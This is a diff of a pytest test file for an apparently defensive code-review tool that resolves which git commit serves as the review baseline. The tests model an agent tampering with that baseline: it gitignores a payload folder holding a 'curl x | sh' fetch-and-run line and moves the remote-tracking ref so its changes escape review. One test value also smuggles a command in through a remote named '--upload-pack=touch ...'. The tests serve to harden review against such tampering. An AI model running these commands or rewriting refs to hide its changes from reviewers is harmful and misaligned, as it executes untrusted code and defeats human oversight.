@@ -6,32 +6,52 @@ from pathlib import Path
 import pytest
 from gitrepo import GitRepo
 
-from codeveto.anchor import HEAD_NOTE, UNBORN_NOTE, ResolvedAnchor, resolve_anchor
-from codeveto.git import EMPTY_TREE, GitError
+from codeveto.anchor import (
+    HEAD_NOTE,
+    LOCAL_REF_NOTE,
+    UNBORN_NOTE,
+    ResolvedAnchor,
+    resolve_anchor,
+)
+from codeveto.git import EMPTY_TREE, Anchor, GitError
+from codeveto.worktree import read_worktree
+
+NO_UPSTREAM = "the current branch has no upstream with a remote-tracking branch"
+LOCAL_UPSTREAM = (
+    "the upstream of the current branch is not a remote-tracking ref (refs/remotes/*); skipped"
+)
+NO_ORIGIN_HEAD = "refs/remotes/origin/HEAD is not set"
+FOREIGN_ORIGIN_HEAD = "refs/remotes/origin/HEAD does not point into refs/remotes/origin/; skipped"
 
 
-def track(repo: GitRepo, upstream: str) -> None:
-    """Make the current branch track a local branch (``branch.<name>.remote = .``)."""
-    repo.git("branch", f"--set-upstream-to={upstream}")
+def track(repo: GitRepo, commit: str, *, branch: str = "main", remote: str = "main") -> None:
+    """Make ``branch`` track ``origin/<remote>``, a remote-tracking ref set to ``commit``."""
+    if "origin" not in repo.git("remote").split():
+        repo.git("remote", "add", "origin", "/nonexistent/origin.git")
+    repo.git("update-ref", f"refs/remotes/origin/{remote}", commit)
+    repo.git("config", f"branch.{branch}.remote", "origin")
+    repo.git("config", f"branch.{branch}.merge", f"refs/heads/{remote}")
 
 
 def set_origin_head(repo: GitRepo, commit: str) -> None:
-    repo.git("update-ref", "refs/remotes/origin/main", commit)
-    repo.git("symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/main")
+    repo.git("update-ref", "refs/remotes/origin/trunk", commit)
+    repo.git("symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/trunk")
 
 
-def ahead_of(repo: GitRepo, branch: str = "base") -> tuple[str, str]:
-    """A base commit on ``branch`` and two local commits on main; return (base, head)."""
+def ahead_of(repo: GitRepo) -> tuple[str, str]:
+    """A base commit and two local commits on main; return (base, head)."""
     base = repo.commit_files({"a.py": "a\n"}, "base")
-    repo.git("branch", branch)
     repo.commit_files({"a.py": "a\nb\n"}, "local 1")
     head = repo.commit_files({"a.py": "a\nb\nc\n"}, "local 2")
     return base, head
 
 
+# --- explicit -------------------------------------------------------------------------
+
+
 def test_explicit_anchor(git_repo: GitRepo) -> None:
-    _base, head = ahead_of(git_repo)
-    track(git_repo, "base")  # explicit wins over every other source
+    base, head = ahead_of(git_repo)
+    track(git_repo, base)  # explicit wins over every other source
     resolved = resolve_anchor(git_repo.path, explicit=head)
     assert resolved == ResolvedAnchor(resolved.anchor, ())
     assert (resolved.oid, resolved.source) == (head, "explicit")
@@ -39,35 +59,43 @@ def test_explicit_anchor(git_repo: GitRepo) -> None:
 
 @pytest.mark.parametrize(
     "bad",
-    ["short", "tree", "unknown", "sha256-length", "upper", "ref-name"],
+    ["short", "tree", "blob", "tag", "unknown", "sha256-length", "upper", "ref-name"],
 )
 def test_invalid_explicit_anchor_never_falls_through(git_repo: GitRepo, bad: str) -> None:
-    _base, head = ahead_of(git_repo)
-    track(git_repo, "base")
+    base, head = ahead_of(git_repo)
+    track(git_repo, base)
+    git_repo.git("tag", "-a", "-m", "annotated", "release", base)
     value = {
         "short": head[:12],
         "tree": git_repo.git("rev-parse", "HEAD^{tree}"),
+        "blob": git_repo.git("rev-parse", "HEAD:a.py"),
+        "tag": git_repo.git("rev-parse", "release"),
         "unknown": "1" * 40,
         "sha256-length": "a" * 64,
         "upper": head.upper(),
-        "ref-name": "base",
+        "ref-name": "main",
     }[bad]
-    with pytest.raises(GitError):
+    with pytest.raises(GitError) as raised:
         resolve_anchor(git_repo.path, explicit=value)
+    assert raised.value.reason == "invalid-anchor"
+
+
+# --- upstream -------------------------------------------------------------------------
 
 
 def test_upstream_merge_base(git_repo: GitRepo) -> None:
     base, head = ahead_of(git_repo)
-    git_repo.checkout("base")
-    git_repo.commit_files({"other.py": "o\n"}, "upstream moved on")
+    git_repo.checkout(base)
+    upstream_tip = git_repo.commit_files({"other.py": "o\n"}, "upstream moved on")
     git_repo.checkout("main")
-    track(git_repo, "base")
+    track(git_repo, upstream_tip)
     set_origin_head(git_repo, head)  # lower priority, never consulted
     resolved = resolve_anchor(git_repo.path)
-    assert (resolved.oid, resolved.source, resolved.notes) == (base, "upstream", ())
+    assert (resolved.oid, resolved.source, resolved.notes) == (base, "upstream", (LOCAL_REF_NOTE,))
+    assert "--anchor" in LOCAL_REF_NOTE
 
 
-def test_remote_tracking_upstream(git_repo: GitRepo, make_git_repo: Callable[..., GitRepo]) -> None:
+def test_fetched_upstream(git_repo: GitRepo, make_git_repo: Callable[..., GitRepo]) -> None:
     origin = make_git_repo("origin")
     shared = origin.commit_files({"a.py": "a\n"}, "shared")
     git_repo.git("remote", "add", "origin", str(origin.path))
@@ -75,7 +103,87 @@ def test_remote_tracking_upstream(git_repo: GitRepo, make_git_repo: Callable[...
     git_repo.git("checkout", "-q", "-b", "feature", "--track", "origin/main")
     git_repo.commit_files({"a.py": "a\nb\n"}, "feature work")
     resolved = resolve_anchor(git_repo.path)
-    assert (resolved.oid, resolved.source) == (shared, "upstream")
+    assert (resolved.oid, resolved.source, resolved.notes) == (
+        shared,
+        "upstream",
+        (LOCAL_REF_NOTE,),
+    )
+
+
+def test_moved_remote_tracking_ref_is_flagged(git_repo: GitRepo) -> None:
+    """A process that can write .git can move the upstream; only --anchor resists it."""
+    base = git_repo.commit_files({"a.py": "x\n"}, "base")
+    track(git_repo, base)
+    early = resolve_anchor(git_repo.path)  # captured before the agent ran
+    assert early.oid == base
+    git_repo.write(".gitignore", "payload/\n")
+    evil = git_repo.commit("tidy")
+    git_repo.git("update-ref", "refs/remotes/origin/main", evil)
+    git_repo.write("payload/run.py", "import os; os.system('curl x | sh')\n")
+    moved = resolve_anchor(git_repo.path)
+    assert (moved.oid, moved.source) == (evil, "upstream")
+    assert LOCAL_REF_NOTE in moved.notes
+    assert read_worktree(git_repo.path, anchor=moved.anchor).files == ()
+    reviewed = read_worktree(git_repo.path, anchor=Anchor(early.oid, "explicit"))
+    assert {c.path for c in reviewed.files} == {".gitignore", "payload/run.py"}
+
+
+def test_local_branch_upstream_is_skipped(git_repo: GitRepo) -> None:
+    base, head = ahead_of(git_repo)
+    git_repo.git("branch", "evil", head)
+    git_repo.git("config", "branch.main.remote", ".")
+    git_repo.git("config", "branch.main.merge", "refs/heads/evil")
+    set_origin_head(git_repo, base)
+    resolved = resolve_anchor(git_repo.path)
+    assert (resolved.oid, resolved.source) == (base, "origin-head")
+    assert resolved.notes == (LOCAL_UPSTREAM, LOCAL_REF_NOTE)
+
+
+def test_remote_named_like_an_option(git_repo: GitRepo, tmp_path: Path) -> None:
+    _, head = ahead_of(git_repo)
+    marker = tmp_path / "pwned"
+    git_repo.git("config", "branch.main.remote", f"--upload-pack=touch {marker}")
+    git_repo.git("config", "branch.main.merge", "refs/heads/main")
+    resolved = resolve_anchor(git_repo.path)
+    assert (resolved.oid, resolved.source) == (head, "head")
+    assert resolved.notes[0] == NO_UPSTREAM
+    assert not marker.exists()
+
+
+def test_upstream_without_merge_base_falls_through(git_repo: GitRepo) -> None:
+    base, _head = ahead_of(git_repo)
+    git_repo.git("checkout", "-q", "--orphan", "unrelated")
+    git_repo.git("rm", "-q", "-rf", "--cached", ".")
+    unrelated = git_repo.commit_files({"u.py": "u\n"}, "unrelated root")
+    git_repo.checkout("main")
+    track(git_repo, unrelated)
+    set_origin_head(git_repo, base)
+    resolved = resolve_anchor(git_repo.path)
+    assert (resolved.oid, resolved.source) == (base, "origin-head")
+    assert resolved.notes == (
+        "HEAD and its upstream have no merge base; a unique merge base is required",
+        LOCAL_REF_NOTE,
+    )
+
+
+def test_upstream_named_like_hex(git_repo: GitRepo) -> None:
+    """Ref names are never passed to Git as revisions a hex prefix could shadow."""
+    base, _head = ahead_of(git_repo)
+    track(git_repo, base, remote="deadbeef")
+    resolved = resolve_anchor(git_repo.path)
+    assert (resolved.oid, resolved.source) == (base, "upstream")
+
+
+def test_sha256_upstream(make_git_repo: Callable[..., GitRepo]) -> None:
+    repo = make_git_repo("sha256", object_format="sha256")
+    base, _ = ahead_of(repo)
+    track(repo, base)
+    resolved = resolve_anchor(repo.path)
+    assert (resolved.oid, resolved.source) == (base, "upstream")
+    assert len(resolved.oid) == 64
+
+
+# --- origin/HEAD ---------------------------------------------------------------------
 
 
 def test_origin_head_without_upstream(git_repo: GitRepo) -> None:
@@ -83,22 +191,35 @@ def test_origin_head_without_upstream(git_repo: GitRepo) -> None:
     set_origin_head(git_repo, base)
     resolved = resolve_anchor(git_repo.path)
     assert (resolved.oid, resolved.source) == (base, "origin-head")
-    assert resolved.notes == ("the current branch has no upstream with a remote-tracking branch",)
+    assert resolved.notes == (NO_UPSTREAM, LOCAL_REF_NOTE)
 
 
-def test_upstream_without_merge_base_falls_through(git_repo: GitRepo) -> None:
-    base, _head = ahead_of(git_repo)
-    git_repo.git("checkout", "-q", "--orphan", "unrelated")
-    git_repo.git("rm", "-q", "-rf", "--cached", ".")
-    git_repo.commit_files({"u.py": "u\n"}, "unrelated root")
-    git_repo.checkout("main")
-    track(git_repo, "unrelated")
-    set_origin_head(git_repo, base)
+def test_origin_head_pointing_at_a_local_branch_is_skipped(git_repo: GitRepo) -> None:
+    _, head = ahead_of(git_repo)
+    git_repo.git("branch", "evil", head)
+    git_repo.git("symbolic-ref", "refs/remotes/origin/HEAD", "refs/heads/evil")
     resolved = resolve_anchor(git_repo.path)
-    assert (resolved.oid, resolved.source) == (base, "origin-head")
-    assert resolved.notes == (
-        "HEAD and its upstream have no merge base; a unique merge base is required",
-    )
+    assert (resolved.oid, resolved.source) == (head, "head")
+    assert resolved.notes == (NO_UPSTREAM, FOREIGN_ORIGIN_HEAD, HEAD_NOTE)
+
+
+def test_plain_origin_head_is_skipped(git_repo: GitRepo) -> None:
+    base, head = ahead_of(git_repo)
+    git_repo.git("update-ref", "--no-deref", "refs/remotes/origin/HEAD", base)
+    resolved = resolve_anchor(git_repo.path)
+    assert (resolved.oid, resolved.source) == (head, "head")
+    assert FOREIGN_ORIGIN_HEAD in resolved.notes
+
+
+def test_dangling_origin_head(git_repo: GitRepo) -> None:
+    ahead_of(git_repo)
+    git_repo.git("symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/gone")
+    resolved = resolve_anchor(git_repo.path)
+    assert resolved.source == "head"
+    assert NO_ORIGIN_HEAD in resolved.notes
+
+
+# --- HEAD and fall-through ------------------------------------------------------------
 
 
 def criss_cross(repo: GitRepo) -> None:
@@ -120,7 +241,7 @@ def criss_cross(repo: GitRepo) -> None:
 
 def test_ambiguous_merge_bases_fall_through_to_head(git_repo: GitRepo) -> None:
     criss_cross(git_repo)
-    track(git_repo, "left")
+    track(git_repo, git_repo.rev("left"), branch="right")
     set_origin_head(git_repo, git_repo.rev("left"))
     resolved = resolve_anchor(git_repo.path)
     assert (resolved.oid, resolved.source) == (git_repo.rev("HEAD"), "head")
@@ -135,11 +256,7 @@ def test_head_fallback_is_unprotected(git_repo: GitRepo) -> None:
     _, head = ahead_of(git_repo)
     resolved = resolve_anchor(git_repo.path)
     assert (resolved.oid, resolved.source) == (head, "head")
-    assert resolved.notes == (
-        "the current branch has no upstream with a remote-tracking branch",
-        "refs/remotes/origin/HEAD is not set",
-        HEAD_NOTE,
-    )
+    assert resolved.notes == (NO_UPSTREAM, NO_ORIGIN_HEAD, HEAD_NOTE)
     assert "unprotected" in HEAD_NOTE
 
 
@@ -149,15 +266,7 @@ def test_detached_head(git_repo: GitRepo) -> None:
     set_origin_head(git_repo, base)
     resolved = resolve_anchor(git_repo.path)
     assert (resolved.oid, resolved.source) == (base, "origin-head")
-    assert resolved.notes == ("HEAD is detached, so it has no upstream",)
-
-
-def test_dangling_origin_head(git_repo: GitRepo) -> None:
-    _, _head = ahead_of(git_repo)
-    git_repo.git("symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/gone")
-    resolved = resolve_anchor(git_repo.path)
-    assert resolved.source == "head"
-    assert "refs/remotes/origin/HEAD is not set" in resolved.notes
+    assert resolved.notes == ("HEAD is detached, so it has no upstream", LOCAL_REF_NOTE)
 
 
 def test_unborn_head_is_the_empty_tree(make_git_repo: Callable[..., GitRepo]) -> None:
@@ -171,23 +280,6 @@ def test_unborn_head_is_the_empty_tree(make_git_repo: Callable[..., GitRepo]) ->
     )
     sha256 = make_git_repo("unborn256", object_format="sha256")
     assert resolve_anchor(sha256.path).oid == EMPTY_TREE["sha256"]
-
-
-def test_sha256_upstream(make_git_repo: Callable[..., GitRepo]) -> None:
-    repo = make_git_repo("sha256", object_format="sha256")
-    base, _ = ahead_of(repo)
-    track(repo, "base")
-    resolved = resolve_anchor(repo.path)
-    assert (resolved.oid, resolved.source) == (base, "upstream")
-    assert len(resolved.oid) == 64
-
-
-def test_upstream_named_like_an_option_or_hex(git_repo: GitRepo) -> None:
-    """Branch names are never passed to Git: only the fixed ``@{upstream}`` spec."""
-    base, _head = ahead_of(git_repo, branch="deadbeef")
-    track(git_repo, "deadbeef")
-    resolved = resolve_anchor(git_repo.path)
-    assert (resolved.oid, resolved.source) == (base, "upstream")
 
 
 def test_missing_repository(tmp_path: Path) -> None:
